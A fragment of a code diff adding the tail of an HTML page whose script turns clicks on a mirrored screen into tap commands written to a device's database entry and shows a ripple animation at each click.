+        const actualX = (clickX / rect.width) * deviceWidth;
+        const actualY = (clickY / rect.height) * deviceHeight;
+        devRef.child('commands/tap').set({ x: actualX, y: actualY });
+        
+        const ripple = document.createElement('div');
+        ripple.style.position = 'absolute';
+        ripple.style.left = clickX + 'px';
+        ripple.style.top = clickY + 'px';
+        ripple.style.width = '20px';
+        ripple.style.height = '20px';
+        ripple.style.transform = 'translate(-50%, -50%)';
+        ripple.style.background = 'rgba(255,255,255,0.7)';
+        ripple.style.borderRadius = '50%';
+        ripple.style.pointerEvents = 'none';
+        ripple.style.animation = 'rippleAnim 0.4s ease-out';
+        e.currentTarget.appendChild(ripple);
+        setTimeout(() => ripple.remove(), 400);
+    }
+    document.head.insertAdjacentHTML('beforeend', '<style>@keyframes rippleAnim { to { transform: translate(-50%, -50%) scale(3); opacity: 0; } }</style>');
+
+    </script>
+</body>
+</html>
